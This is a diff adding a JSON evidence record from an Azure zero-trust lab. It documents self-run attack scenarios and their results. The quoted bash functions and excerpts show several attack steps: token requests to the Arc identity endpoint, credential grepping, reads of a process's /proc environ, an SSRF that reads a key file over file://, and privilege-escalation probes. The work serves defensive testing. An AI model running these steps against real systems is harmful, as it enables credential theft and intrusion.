@@ -1,0 +1,1118 @@
+{
+ "about": "Recorded evidence from one real run of the lab against Azure on 2026-10-28. Nothing in this file is live. Excerpts are cut verbatim from the evidence files (colour codes removed), then redacted; every redaction is listed below.",
+ "source": {
+  "repo": "Saivignesh-1177/azure-iam-zero-trust-lab",
+  "commit": "c69f02d847c85d493cb0189aa1405694711464f0",
+  "folder": "evidence/2026-10-28/",
+  "recorded_on": "2026-10-28"
+ },
+ "sha256sums": "5c04d025c4efda7410745713a4946cf6b9b185071d460386d8ec8ceef962ae59 *EVD-001-bicep-build.txt\n49991672f9d7e9de40560dd19d158944faa66a8f70a11a1305059ec8a17d0933 *EVD-002-pytest.txt\nd13fe7a34e2ae8b1fd4884a4921c0993f6cb021597f292fd4c120053f2219994 *EVD-003-iac-and-secret-scan.txt\n8bc1f88202943672bdd891429158b88fd384ffcf3d39359e3fd95fc902b04aa7 *EVD-004-workload-role-assignments.json\ne648effdf4aacaee272ed7e594b2920da8d3f1e38c7bf18a3f17c45d1313fc03 *EVD-004b-admin-vault-roles.json\n0aa89fa6b39870984f322a8f9d1e97f3ac55a126f68b61ad6f81373cae239184 *EVD-005-keyvault-config.json\n48d7d134631d7d08ce5e2b561493eef8664b5a714c4153c6c4cdb3a52e890d26 *EVD-006-keyvault-diagnostic-settings.json\n9be532181598e412e3de29b412a10d7a0cbf48d3e4634dd0ec03d2527a52e66f *EVD-006b-activity-log-export.json\nd4484f7cb384518ff0c2333ed359c67772de19c08d286e4841c521822f523a54 *EVD-007-verify-run.txt\n859020d1d122dee0a28803d6b451e0ab0dcfa9a9a273ea96d87a8818902ac1fb *EVD-008-policy-states.txt\n166d33c5d49bd9d4a9a408d89720415967320fbdc621142b0e15f9e3295bad8e *EVD-008b-policy-noncompliant.json\n3baea144a4483c63cb7d1c8c92920ba02c3a0423f8a30c6e77511b9604d66f82 *EVD-009-kql-kv-access-from-unexpected-network.json\nb27109cd9c02f19364d01299f149b4923499b79dac479c017a115a120074a2e4 *EVD-009-kql-kv-denied-access.json\nf17e321b74298f7ed879773c2ba7d711a326e53a7f728277bebf2eb6d0ab44b5 *EVD-009-kql-kv-secret-reads-by-identity.json\n44ce5c68bc3f1ffbf129bad0d55b16c5f7533bf9ef2e9fa473d281d74df73746 *EVD-009-kql-logging-and-vault-tampering.json\n4828fb45ce9421de33c2b09cd610306e396e538c740a37a1bc38ba204f1604f3 *EVD-009-kql-policy-noncompliance.json\n934da27a7397e01ced9c2f54e8fff7f526045e57a194a526c5cea51117464033 *EVD-009-kql-rbac-changes.json\n847fe9cf6c7467626caffe887cb6a02db5f57186245ea993c1f2b85d8ab6bd6c *EVD-010-federated-credential.json\n567198953d2839d081bd9175a1308547e566b4bb1c966d94bd60dcd26d5eab5e *EVD-010b-ci-role-assignments.json\n37517e5f3dc66819f61f5a7bb8ace1921282415f10551d2defa5c3eb0985b570 *EVD-010c-ci-client-secrets-should-be-empty.json\nd64742be7e26f7a1e775ab6ed2d7e9176c161cb0d58da2fa64df1cca9aeb81d5 *EVD-010d-pipeline-deploy-run.txt\n5755a5b08ffddc69d170ed267343d71f47f49b0cd8777fb4ca05ee58c6af59a6 *EVD-012-defender-recommendations.txt\nca02bdc6a82a0c75d9267e265b6c9058d8862dc89a71c5fadc86880a94b62a7f *EVD-013-attacks-20261028T142641.txt\nae78af59e51baf295ec5394f5099760b65e6ce7515afe35805e13832aa486e52 *EVD-013-attacks-20261028T142922.txt\n157e75edc27458014f771a9932ff446663c75b02a3de73af8029c9794ae682ef *EVD-013-attacks-20261028T142956.txt\na7936c7e013f1348dce9470a7f7fbe4ba3a4b3e501ce5c9dd5a451c3c3bb1e17 *EVD-013-attacks-20261028T143024.txt\na7936c7e013f1348dce9470a7f7fbe4ba3a4b3e501ce5c9dd5a451c3c3bb1e17 *EVD-013-attacks-20261028T143048.txt\n9f5637681b87458b83bc1e7e4114c60b67c2ef4584e56b8be829aada2737c331 *EVD-013-attacks-20261028T143118.txt\nd5f439025bd687c64e6927ac60bca9f45105b2d505deaafb28d78e2dd213eb96 *EVD-013-attacks-20261028T143445.txt\n12d6fa2802b048813d61666a69b89cd1ae49fd0f06f774e3d112a6907961f0f3 *EVD-013-attacks-20261028T143827.txt\n0b7a6de1bca353f8e5fc0889f3e6ea3256a8a0a4c8ffab0cb835e71c3af14dcd *EVD-013-attacks-20261028T144241.txt\n1fdf7ceec7ac60c9bce4d5caba6c6166b0537c661eaa1d58002dd9a96fad839a *EVD-013b-arc-server-probes.txt\n",
+ "files": {
+  "EVD-013-attacks-20261028T143445.txt": {
+   "evidence": "EVD-013",
+   "sha256": "d5f439025bd687c64e6927ac60bca9f45105b2d505deaafb28d78e2dd213eb96",
+   "bytes": 6064
+  },
+  "EVD-013-attacks-20261028T142641.txt": {
+   "evidence": "EVD-013",
+   "sha256": "ca02bdc6a82a0c75d9267e265b6c9058d8862dc89a71c5fadc86880a94b62a7f",
+   "bytes": 4124
+  },
+  "EVD-013-attacks-20261028T144241.txt": {
+   "evidence": "EVD-013",
+   "sha256": "0b7a6de1bca353f8e5fc0889f3e6ea3256a8a0a4c8ffab0cb835e71c3af14dcd",
+   "bytes": 1778
+  },
+  "EVD-013-attacks-20261028T143827.txt": {
+   "evidence": "EVD-013",
+   "sha256": "12d6fa2802b048813d61666a69b89cd1ae49fd0f06f774e3d112a6907961f0f3",
+   "bytes": 864
+  },
+  "EVD-001-bicep-build.txt": {
+   "evidence": "EVD-001",
+   "sha256": "5c04d025c4efda7410745713a4946cf6b9b185071d460386d8ec8ceef962ae59",
+   "bytes": 92
+  },
+  "EVD-002-pytest.txt": {
+   "evidence": "EVD-002",
+   "sha256": "49991672f9d7e9de40560dd19d158944faa66a8f70a11a1305059ec8a17d0933",
+   "bytes": 100
+  },
+  "EVD-003-iac-and-secret-scan.txt": {
+   "evidence": "EVD-003",
+   "sha256": "d13fe7a34e2ae8b1fd4884a4921c0993f6cb021597f292fd4c120053f2219994",
+   "bytes": 125
+  },
+  "EVD-007-verify-run.txt": {
+   "evidence": "EVD-007",
+   "sha256": "d4484f7cb384518ff0c2333ed359c67772de19c08d286e4841c521822f523a54",
+   "bytes": 1562
+  },
+  "EVD-009-kql-kv-denied-access.json": {
+   "evidence": "EVD-009",
+   "sha256": "b27109cd9c02f19364d01299f149b4923499b79dac479c017a115a120074a2e4",
+   "bytes": 689
+  },
+  "EVD-010-federated-credential.json": {
+   "evidence": "EVD-010",
+   "sha256": "847fe9cf6c7467626caffe887cb6a02db5f57186245ea993c1f2b85d8ab6bd6c",
+   "bytes": 410
+  },
+  "EVD-010c-ci-client-secrets-should-be-empty.json": {
+   "evidence": "EVD-010",
+   "sha256": "37517e5f3dc66819f61f5a7bb8ace1921282415f10551d2defa5c3eb0985b570",
+   "bytes": 3
+  },
+  "EVD-010b-ci-role-assignments.json": {
+   "evidence": "EVD-010",
+   "sha256": "567198953d2839d081bd9175a1308547e566b4bb1c966d94bd60dcd26d5eab5e",
+   "bytes": 738
+  },
+  "EVD-010d-pipeline-deploy-run.txt": {
+   "evidence": "EVD-010",
+   "sha256": "d64742be7e26f7a1e775ab6ed2d7e9176c161cb0d58da2fa64df1cca9aeb81d5",
+   "bytes": 918
+  },
+  "EVD-012-defender-recommendations.txt": {
+   "evidence": "EVD-012",
+   "sha256": "5755a5b08ffddc69d170ed267343d71f47f49b0cd8777fb4ca05ee58c6af59a6",
+   "bytes": 1053
+  },
+  "EVD-008-policy-states.txt": {
+   "evidence": "EVD-008",
+   "sha256": "859020d1d122dee0a28803d6b451e0ab0dcfa9a9a273ea96d87a8818902ac1fb",
+   "bytes": 1296
+  }
+ },
+ "sources": {
+  "app/zt_app.py": "68df12087d346b898f5b12ecb78385226c555e72f0c484bec0581b0db7ebbd35",
+  "attacks/run-attacks.sh": "2e1f2500f096ffb6dd4e6c9e13bfb484feaaf6599dd2c0b21988424b974d51d8",
+  "tests/test_app_ssrf_guard.py": "3125f74dd881c476c3d1e518efc482fca366a4d98c7b3f946522e77137873d3b",
+  "tests/test_traceability.py": "0a057c46c43dae4f460e626bfbc15258775889935ff065cdfd026bcd3a8452e5",
+  "controls/control-mapping.csv": "35ac88d4bd7460014f97f2fd2ddb7589cea5d953f8e8825e5c4b581c44fc3e92",
+  "threat-model.md": "9ee6bf3bf581882b5b7c82f1266c0237c4f2f745c84fc070001ce4d085af6c68",
+  "evidence/README.md": "1a5bad841525b3a603f317419cc61be0005892619098906e5eb2d7ee576509a2",
+  "README.md": "e32a8b6ba1a71e6d9064319476d27c7f8f6f414c2126fcdaf8a51971b7107cc6",
+  "EVIDENCE_POLICY.md": "3a0c342bdf1b8c8cf7ba08fbf78db9965fed47f5b25487f0596b064502ba3d52"
+ },
+ "scenarios": [
+  {
+   "id": "A01",
+   "title": "Insider asks Arc for the machine's token",
+   "attacker_starts_as": "intern (no sudo)",
+   "attck": "T1528",
+   "threat": "T16",
+   "controls": [
+    "AC-6",
+    "IA-9"
+   ],
+   "command": {
+    "source": "attacks/run-attacks.sh",
+    "function": "a01",
+    "text": "a01() {\n  banner \"A01 Insider: low-privilege user tries to mint an Arc token\" \\\n    \"ATT&CK T1528 · threat T16 · controls AC-6, IA-9 · expect: challenge path visible, key file unreadable, no token\"\n  out=$(as intern 'R=$(curl -s -D - -o /dev/null -H Metadata:true \"http://localhost:40342/metadata/identity/oauth2/token?api-version=2020-06-01&resource=https://vault.azure.net\" | grep -i ^WWW-Authenticate | sed \"s/.*realm=//\" | tr -d \"\\r\"); echo \"realm=$R\"; cat \"$R\" 2>&1 | head -1')\n  echo \"$out\"\n  check \"intern cannot read the Arc challenge key\" \"Permission denied\" \"$out\"\n}\n"
+   },
+   "steps": [
+    {
+     "move": "Ask the local identity endpoint for a token, then read the challenge key file",
+     "result": "Permission denied",
+     "verdict": "held",
+     "evidence": "EVD-013",
+     "file": "EVD-013-attacks-20261028T143445.txt",
+     "recorded": "2026-10-28 14:34:45 (laptop local time, from the transcript's file name)",
+     "excerpt": "### A01 Insider: low-privilege user tries to mint an Arc token\nATT&CK T1528 · threat T16 · controls AC-6, IA-9 · expect: challenge path visible, key file unreadable, no token\nrealm=/var/opt/azcmagent/tokens/<GUID>.key\ncat: /var/opt/azcmagent/tokens/<GUID>.key: Permission denied\nPASS intern cannot read the Arc challenge key",
+     "excerpt_sha256": "321044bf6d0d244b17dd428b2e59db9dc46f9adaad96aef81f1839f585b999db"
+    }
+   ],
+   "history": []
+  },
+  {
+   "id": "A02",
+   "title": "Hunt for credentials on disk and in the app's memory",
+   "attacker_starts_as": "intern",
+   "attck": "T1552.001, T1552.007",
+   "threat": "T01",
+   "controls": [
+    "IA-5(7)"
+   ],
+   "command": {
+    "source": "attacks/run-attacks.sh",
+    "function": "a02",
+    "text": "a02() {\n  banner \"A02 Credential hunting on disk and in process memory\" \\\n    \"ATT&CK T1552.001, T1552.007 · threat T01 · controls IA-5(7) · expect: no secret material anywhere\"\n  out=$(as intern 'grep -rIiE \"password|secret|AccountKey|client_secret|BEGIN .*PRIVATE\" /opt/zt-app /etc/zt-app /etc/environment 2>&1 | grep -v \"Permission denied\" | head; echo \"---environ\"; cat /proc/$(pgrep -u ztapp -f zt_app.py | head -1)/environ 2>&1 | head -c 200')\n  echo \"$out\"\n  check \"app process environment unreadable to other users\" \"Permission denied\" \"$out\"\n  hits=$(echo \"$out\" | grep -cE \"AccountKey=|client_secret *=|PRIVATE KEY\" || true)\n  check \"no credential strings found\" \"0\" \"$hits\"\n}\n"
+   },
+   "steps": [
+    {
+     "move": "grep the app, its config and /etc/environment for credentials; read the app's /proc environ",
+     "result": "PASS no credential strings found",
+     "verdict": "held",
+     "evidence": "EVD-013",
+     "file": "EVD-013-attacks-20261028T143445.txt",
+     "recorded": "2026-10-28 14:34:45 (laptop local time, from the transcript's file name)",
+     "excerpt": "### A02 Credential hunting on disk and in process memory\nATT&CK T1552.001, T1552.007 · threat T01 · controls IA-5(7) · expect: no secret material anywhere\n/opt/zt-app/zt_app.py:\"\"\"zt-app: the on-prem workload. Reads ONE secret from Azure Key Vault using the Azure Arc\n/opt/zt-app/zt_app.py:managed identity of the server it runs on - no password, key, or connection string anywhere.\n/opt/zt-app/zt_app.py:  GET /secret-check     fetches the secret and returns its length + SHA-256 prefix (never the value)\n/opt/zt-app/zt_app.py:Config (environment, non-secret): ZT_VAULT_NAME, ZT_SECRET_NAME, ZT_PORT, ZT_VULN_SSRF\n/opt/zt-app/zt_app.py:SECRET = os.environ.get(\"ZT_SECRET_NAME\", \"app-db-password\")\n/opt/zt-app/zt_app.py:def read_secret() -> str:\n/opt/zt-app/zt_app.py:    hit = _cache.get(SECRET)\n/opt/zt-app/zt_app.py:    req = urllib.request.Request(f\"https://{VAULT}.vault.azure.net/secrets/{SECRET}?api-version=7.4\",\n/opt/zt-app/zt_app.py:    _cache[SECRET] = (value, time.time() + 300)   # 5-minute cache: fewer vault calls, fast revocation\n/opt/zt-app/zt_app.py:        if path.path == \"/secret-check\":\n---environ\ncat: /proc/13013/environ: Permission denied\nPASS app process environment unreadable to other users\nPASS no credential strings found",
+     "excerpt_sha256": "7480296ea3ed5630c172327c8e3ac167c0e8be50225e8a80d30346005319bf01"
+    }
+   ],
+   "history": []
+  },
+  {
+   "id": "A03",
+   "title": "SSRF to the identity endpoint (OWASP A10), app restarted with ZT_VULN_SSRF=1",
+   "attacker_starts_as": "anonymous HTTP client on the lab network",
+   "attck": "T1190 -> T1528",
+   "threat": "T17",
+   "controls": [
+    "SC-7",
+    "SI-10"
+   ],
+   "command": {
+    "source": "attacks/run-attacks.sh",
+    "function": "a03",
+    "text": "a03() {\n  banner \"A03 SSRF -> steal the workload identity (OWASP A10)\" \\\n    \"ATT&CK T1190 → T1528 · threat T17 · controls SC-7, SI-10 · app restarted with ZT_VULN_SSRF=1 for this test\"\n  as ztadmin \"sudo sed -i 's/^ZT_VULN_SSRF=.*/ZT_VULN_SSRF=1/' /etc/zt-app/app.env && sudo systemctl restart zt-app\" && sleep 2\n  enc() { \"$PY\" -c 'import sys,urllib.parse; print(urllib.parse.quote(sys.argv[1], safe=\"\"))' \"$1\"; }\n  step1=$(curl -s \"$APP/fetch?url=$(enc 'http://localhost:40342/metadata/identity/oauth2/token?api-version=2020-06-01&resource=https://vault.azure.net')\")\n  echo \"step 1 (HIMDS via SSRF): $step1\"\n  check \"HIMDS answers SSRF with a 401 challenge, not a token\" '\"status\": 401' \"$step1\"\n  realm=$(echo \"$step1\" | \"$PY\" -c 'import sys,json; print((json.load(sys.stdin).get(\"www_authenticate\") or \"\").split(\"realm=\")[-1])')\n  step2=$(curl -s \"$APP/fetch?url=$(enc \"file://$realm\")\")\n  # Never print the key itself - only whether the read worked.\n  leaked=$(echo \"$step2\" | \"$PY\" -c 'import sys,json; d=json.load(sys.stdin); b=d.get(\"body\") or \"\"; print(\"yes\" if b and \"error\" not in d else \"no\")')\n  echo \"step 2 (file:// read of the key via SSRF): key readable = $leaked\"\n  if [[ \"$leaked\" == \"yes\" ]]; then\n    warn \"FINDING F-005: SSRF reads the Arc challenge key via file:// (app is in group himds). Fix: allow-list URL schemes/hosts.\"\n  else\n    pass \"file:// blocked - challenge key not readable through SSRF\"\n  fi\n  step3=$(curl -s -H \"Authorization: Basic stolen\" \"$APP/fetch?url=$(enc 'http://localhost:40342/metadata/identity/oauth2/token?api-version=2020-06-01&resource=https://vault.azure.net')\")\n  check \"attacker cannot add the Authorization header through SSRF -> still no token\" '\"status\": 401' \"$step3\"\n  as ztadmin \"sudo sed -i 's/^ZT_VULN_SSRF=.*/ZT_VULN_SSRF=0/' /etc/zt-app/app.env && sudo systemctl restart zt-app\"\n  sleep 2\n  check \"vulnerable endpoint disabled again\" '\"not found\"' \"$(curl -s \"$APP/fetch?url=http://example.com\")\"\n}\n"
+   },
+   "steps": [
+    {
+     "move": "Make the app fetch the Arc identity endpoint (HIMDS)",
+     "result": "\"status\": 401",
+     "verdict": "held",
+     "evidence": "EVD-013",
+     "file": "EVD-013-attacks-20261028T143445.txt",
+     "recorded": "2026-10-28 14:34:45 (laptop local time, from the transcript's file name)",
+     "excerpt": "step 1 (HIMDS via SSRF): {\"status\": 401, \"www_authenticate\": \"Basic realm=/var/opt/azcmagent/tokens/<GUID>.key\", \"body\": \"{\\\"error\\\":\\\"unauthorized_client\\\",\\\"error_description\\\":\\\"Missing Basic Authorization header\\\",\\\"error_codes\\\":[401],\\\"timestamp\\\":\\\"2026-10-28 19:34:50.874226807 +0000 UTC m=+843.853709520\\\",\\\"trace_id\\\":\\\"\\\",\\\"correlation_id\\\":\\\"<GUID>\\\"}\\n\"}\nPASS HIMDS answers SSRF with a 401 challenge, not a token",
+     "excerpt_sha256": "a731004578cb4c3f997fae876a8b0f34df0629ae74dc582284ad3df28afdd675"
+    },
+    {
+     "move": "Make the app read the challenge key over file://",
+     "result": "key readable = yes",
+     "verdict": "finding",
+     "evidence": "EVD-013",
+     "file": "EVD-013-attacks-20261028T143445.txt",
+     "recorded": "2026-10-28 14:34:45 (laptop local time, from the transcript's file name)",
+     "excerpt": "step 2 (file:// read of the key via SSRF): key readable = yes\nWARN FINDING F-005: SSRF reads the Arc challenge key via file:// (app is in group himds). Fix: allow-list URL schemes/hosts.",
+     "excerpt_sha256": "4018513f378a54c195adef9650b4c6ce71b697d4c7c1804164d1c194a83160a2",
+     "note": "F-005, fixed and re-tested in A08"
+    },
+    {
+     "move": "Send an Authorization header through the SSRF",
+     "result": "still no token",
+     "verdict": "held",
+     "evidence": "EVD-013",
+     "file": "EVD-013-attacks-20261028T143445.txt",
+     "recorded": "2026-10-28 14:34:45 (laptop local time, from the transcript's file name)",
+     "excerpt": "PASS attacker cannot add the Authorization header through SSRF -> still no token",
+     "excerpt_sha256": "b8d02d318516cdda7953f7b77b15d908b021d1843f1ce00380fcdfdfd8ddb96f"
+    },
+    {
+     "move": "Check the vulnerable endpoint is off again",
+     "result": "disabled again",
+     "verdict": "held",
+     "evidence": "EVD-013",
+     "file": "EVD-013-attacks-20261028T143445.txt",
+     "recorded": "2026-10-28 14:34:45 (laptop local time, from the transcript's file name)",
+     "excerpt": "PASS vulnerable endpoint disabled again",
+     "excerpt_sha256": "690cde420ccfa98379909030d8186ffff4ae00ba6b569f2981f4b047a78facbb"
+    }
+   ],
+   "history": [
+    {
+     "move": "First run: the transcript's key-file line was removed by the run's own redaction",
+     "result": "<REDACTED: challenge key body removed>",
+     "verdict": "recorded",
+     "evidence": "EVD-013",
+     "file": "EVD-013-attacks-20261028T142641.txt",
+     "recorded": "2026-10-28 14:26:41 (laptop local time, from the transcript's file name)",
+     "excerpt": "step 2 (file:// read of key via SSRF): <REDACTED: challenge key body removed>",
+     "excerpt_sha256": "1cb3721dec46d3bd79b99a35d5b6306c9559f22d92418b47e1fbdc7da043dea8"
+    }
+   ]
+  },
+  {
+   "id": "A08",
+   "title": "Re-test F-005 after the fix (ZT_VULN_SSRF=2: scheme allow-list, internal-IP block, no redirects)",
+   "attacker_starts_as": "anonymous HTTP client on the lab network",
+   "attck": "OWASP SSRF Prevention Cheat Sheet",
+   "threat": "T17",
+   "controls": [
+    "SI-10"
+   ],
+   "command": {
+    "source": "attacks/run-attacks.sh",
+    "function": "a08",
+    "text": "a08() {\n  banner \"A08 Re-test F-005 after the fix (ZT_VULN_SSRF=2: scheme allow-list, internal-IP block, no redirects)\" \\\n    \"OWASP SSRF Prevention Cheat Sheet · threat T17 · control SI-10 · expect: every internal target blocked with 400\"\n  as ztadmin \"sudo sed -i 's/^ZT_VULN_SSRF=.*/ZT_VULN_SSRF=2/' /etc/zt-app/app.env && sudo systemctl restart zt-app\" && sleep 2\n  enc() { \"$PY\" -c 'import sys,urllib.parse; print(urllib.parse.quote(sys.argv[1], safe=\"\"))' \"$1\"; }\n  for target in \"file:///var/opt/azcmagent/tokens/x.key\" \\\n                \"http://localhost:40342/metadata/identity/oauth2/token?api-version=2020-06-01&resource=https://vault.azure.net\" \\\n                \"http://127.0.0.1:40342/\" \"http://2130706433:40342/\" \"http://[::1]:40342/\" \\\n                \"http://169.254.169.254/metadata/instance\" \"http://<redacted:ip>/\" \"gopher://localhost:40342/\"; do\n    r=$(curl -s \"$APP/fetch?url=$(enc \"$target\")\")\n    check \"blocked: ${target:0:60}\" '\"error\": \"blocked\"' \"$r\"\n  done\n  r=$(curl -s \"$APP/fetch?url=$(enc https://example.com)\")\n  check \"legitimate external URL still works\" '\"status\": 200' \"$r\"\n  as ztadmin \"sudo sed -i 's/^ZT_VULN_SSRF=.*/ZT_VULN_SSRF=0/' /etc/zt-app/app.env && sudo systemctl restart zt-app\"\n  sleep 2\n}\n"
+   },
+   "steps": [
+    {
+     "move": "Eight internal or non-HTTP targets",
+     "result": "PASS blocked: gopher://localhost:40342/",
+     "verdict": "held",
+     "evidence": "EVD-013",
+     "file": "EVD-013-attacks-20261028T144241.txt",
+     "recorded": "2026-10-28 14:42:41 (laptop local time, from the transcript's file name)",
+     "excerpt": "PASS blocked: file:///var/opt/azcmagent/tokens/x.key\nPASS blocked: http://localhost:40342/metadata/identity/oauth2/token?api-ve\nPASS blocked: http://127.0.0.1:40342/\nPASS blocked: http://2130706433:40342/\nPASS blocked: http://[::1]:40342/\nPASS blocked: http://169.254.169.254/metadata/instance\nPASS blocked: http://<redacted:ip>/\nPASS blocked: gopher://localhost:40342/",
+     "excerpt_sha256": "1161171ca6d82cc46b4fef985d8a48cabca90c28c8229741d226e59dddff6ac5"
+    },
+    {
+     "move": "A legitimate external URL",
+     "result": "legitimate external URL still works",
+     "verdict": "held",
+     "evidence": "EVD-013",
+     "file": "EVD-013-attacks-20261028T144241.txt",
+     "recorded": "2026-10-28 14:42:41 (laptop local time, from the transcript's file name)",
+     "excerpt": "PASS legitimate external URL still works",
+     "excerpt_sha256": "2450c77e5edaf69290e30bc3c390abcc0ac3db18696ac467e40ab621bbedd2cf"
+    }
+   ],
+   "history": []
+  },
+  {
+   "id": "A04",
+   "title": "Assume breach: root on the server, what is the blast radius?",
+   "attacker_starts_as": "ztadmin + sudo",
+   "attck": "T1555.006, T1098.003",
+   "threat": "T03, T04",
+   "controls": [
+    "AC-6",
+    "AC-6(10)"
+   ],
+   "command": {
+    "source": "attacks/run-attacks.sh",
+    "function": "a04",
+    "text": "a04() {\n  banner \"A04 Assume breach: attacker is ROOT on the server — what is the blast radius?\" \\\n    \"ATT&CK T1555.006, T1098.003 · threats T03, T04 · controls AC-6, AC-6(10) · expect: 1 secret readable, everything else 403\"\n  scp \"${SSH_OPTS[@]}\" -q scripts/vm/probe.sh \"ztadmin@$VM_IP:/tmp/probe.sh\"\n  out=$(as ztadmin \"sudo bash /tmp/probe.sh none $OUT_keyVaultName $SUB_ID $OUT_appSecretName $OUT_decoySecretName; rm -f /tmp/probe.sh\")\n  echo \"$out\" | tee \"$STATE/probes-arc.txt\"\n  check \"root gets a token (expected: it IS the workload)\" \"imds_token http=200\" \"$out\"\n  check \"can read app secret (by design)\"                  \"read_app_secret http=200\" \"$out\"\n  check \"cannot read decoy secret\"                         \"read_decoy_secret http=403\" \"$out\"\n  check \"cannot list secrets\"                              \"list_secrets http=403\" \"$out\"\n  check \"cannot overwrite secret\"                          \"write_secret http=403\" \"$out\"\n  check \"cannot delete secret\"                             \"delete_secret http=403\" \"$out\"\n  check \"sees zero resource groups (ARM filters lists)\"   \"arm_list_rgs http=200 items=0\" \"$out\"\n  check \"cannot read the resource group\"                  \"arm_read_rg http=403\" \"$out\"\n  check \"cannot grant itself Owner (escalation)\"          \"arm_escalate_owner http=403\" \"$out\"\n  check \"cannot read the directory\"                        \"graph_list_users http=403\" \"$out\"\n  echo \"(internet_egress is informational on-prem: no egress filtering on a home NAT -> RISK-08)\"\n}\n"
+   },
+   "steps": [
+    {
+     "move": "imds_token",
+     "result": "imds_token http=200",
+     "verdict": "by design",
+     "evidence": "EVD-013",
+     "file": "EVD-013-attacks-20261028T143445.txt",
+     "recorded": "2026-10-28 14:34:45 (laptop local time, from the transcript's file name)",
+     "excerpt": "PROBE imds_token http=200",
+     "excerpt_sha256": "2fdca6befd0ba16527c7b27b49908ab3523c3ca63fe2a1503b83edbd28303ff7",
+     "note": "root IS the workload, so it gets the workload's token"
+    },
+    {
+     "move": "read_app_secret",
+     "result": "read_app_secret http=200",
+     "verdict": "by design",
+     "evidence": "EVD-013",
+     "file": "EVD-013-attacks-20261028T143445.txt",
+     "recorded": "2026-10-28 14:34:45 (laptop local time, from the transcript's file name)",
+     "excerpt": "PROBE read_app_secret http=200 len=36 sha256_12=<redacted:secret-hash-prefix>",
+     "excerpt_sha256": "7b84ff529f70bdd42016ee0742899dfd32f96d7698a58433ac1358981735096d",
+     "note": "the one permitted action"
+    },
+    {
+     "move": "read_decoy_secret",
+     "result": "read_decoy_secret http=403",
+     "verdict": "held",
+     "evidence": "EVD-013",
+     "file": "EVD-013-attacks-20261028T143445.txt",
+     "recorded": "2026-10-28 14:34:45 (laptop local time, from the transcript's file name)",
+     "excerpt": "PROBE read_decoy_secret http=403 error=Forbidden inner=ForbiddenByRbac",
+     "excerpt_sha256": "4feedb8ab464730a29122c33398c742bf2420f7a50fe011402f04a37305b9c56"
+    },
+    {
+     "move": "list_secrets",
+     "result": "list_secrets http=403",
+     "verdict": "held",
+     "evidence": "EVD-013",
+     "file": "EVD-013-attacks-20261028T143445.txt",
+     "recorded": "2026-10-28 14:34:45 (laptop local time, from the transcript's file name)",
+     "excerpt": "PROBE list_secrets http=403 error=Forbidden inner=ForbiddenByRbac",
+     "excerpt_sha256": "92319b2ebb9e0af41a7a6da638288cd673e6e25a6cd49db2432b6c17cddec188"
+    },
+    {
+     "move": "write_secret",
+     "result": "write_secret http=403",
+     "verdict": "held",
+     "evidence": "EVD-013",
+     "file": "EVD-013-attacks-20261028T143445.txt",
+     "recorded": "2026-10-28 14:34:45 (laptop local time, from the transcript's file name)",
+     "excerpt": "PROBE write_secret http=403 error=Forbidden inner=ForbiddenByRbac",
+     "excerpt_sha256": "623f18ad44f837200430931718e482692cc37c5947f1da7db56e75c5d0c6480f"
+    },
+    {
+     "move": "delete_secret",
+     "result": "delete_secret http=403",
+     "verdict": "held",
+     "evidence": "EVD-013",
+     "file": "EVD-013-attacks-20261028T143445.txt",
+     "recorded": "2026-10-28 14:34:45 (laptop local time, from the transcript's file name)",
+     "excerpt": "PROBE delete_secret http=403 error=Forbidden inner=ForbiddenByRbac",
+     "excerpt_sha256": "e53345b2ef8561092c30e1b6bc7b89874a22bc763ef463c88ce791ca44398e7e"
+    },
+    {
+     "move": "arm_list_rgs",
+     "result": "arm_list_rgs http=200 items=0",
+     "verdict": "held",
+     "evidence": "EVD-013",
+     "file": "EVD-013-attacks-20261028T143445.txt",
+     "recorded": "2026-10-28 14:34:45 (laptop local time, from the transcript's file name)",
+     "excerpt": "PROBE arm_list_rgs http=200 items=0",
+     "excerpt_sha256": "abea278b1e89d68fa391cf4577bed35019a7b6205c0ecbb413cb8118bf928d11",
+     "note": "ARM list calls return 200 with only what you may see: 0 items"
+    },
+    {
+     "move": "arm_read_rg",
+     "result": "arm_read_rg http=403",
+     "verdict": "held",
+     "evidence": "EVD-013",
+     "file": "EVD-013-attacks-20261028T143445.txt",
+     "recorded": "2026-10-28 14:34:45 (laptop local time, from the transcript's file name)",
+     "excerpt": "PROBE arm_read_rg http=403 error=AuthorizationFailed inner=",
+     "excerpt_sha256": "03973cee3d2765c6bd1d541605a285be2963682db6e03e02dad8d87f105ece42"
+    },
+    {
+     "move": "arm_escalate_owner",
+     "result": "arm_escalate_owner http=403",
+     "verdict": "held",
+     "evidence": "EVD-013",
+     "file": "EVD-013-attacks-20261028T143445.txt",
+     "recorded": "2026-10-28 14:34:45 (laptop local time, from the transcript's file name)",
+     "excerpt": "PROBE arm_escalate_owner http=403 error=AuthorizationFailed inner=",
+     "excerpt_sha256": "a001b85af82d8fc3b7fcd6c9b7782239510238fed8c96c14ce1035ae0368190f"
+    },
+    {
+     "move": "graph_list_users",
+     "result": "graph_list_users http=403",
+     "verdict": "held",
+     "evidence": "EVD-013",
+     "file": "EVD-013-attacks-20261028T143445.txt",
+     "recorded": "2026-10-28 14:34:45 (laptop local time, from the transcript's file name)",
+     "excerpt": "PROBE graph_list_users http=403 error=Authorization_RequestDenied inner=",
+     "excerpt_sha256": "0e0e7dcb89ef291f81e9b92f7f7b0729e2c75f92769f5316eb4677a50604c861"
+    },
+    {
+     "move": "internet_egress",
+     "result": "internet_egress http=200",
+     "verdict": "informational",
+     "evidence": "EVD-013",
+     "file": "EVD-013-attacks-20261028T143445.txt",
+     "recorded": "2026-10-28 14:34:45 (laptop local time, from the transcript's file name)",
+     "excerpt": "PROBE internet_egress http=200 body=non-json",
+     "excerpt_sha256": "5cf1ca470a20c6117a0ad227f3713f9680aeeceda82f9b384b589aef1c9826f1",
+     "note": "no egress filtering on a home NAT: RISK-08"
+    },
+    {
+     "move": "The script's verdicts on those probes",
+     "result": "PASS cannot grant itself Owner (escalation)",
+     "verdict": "held",
+     "evidence": "EVD-013",
+     "file": "EVD-013-attacks-20261028T143445.txt",
+     "recorded": "2026-10-28 14:34:45 (laptop local time, from the transcript's file name)",
+     "excerpt": "PASS root gets a token (expected: it IS the workload)\nPASS can read app secret (by design)\nPASS cannot read decoy secret\nPASS cannot list secrets\nPASS cannot overwrite secret\nPASS cannot delete secret\nPASS sees zero resource groups (ARM filters lists)\nPASS cannot read the resource group\nPASS cannot grant itself Owner (escalation)\nPASS cannot read the directory\n(internet_egress is informational on-prem: no egress filtering on a home NAT -> RISK-08)",
+     "excerpt_sha256": "1287e398e762bd039d3cb85af4a0fd90f21ed7f719d7f72bf7bacd2f308fd467"
+    }
+   ],
+   "history": [
+    {
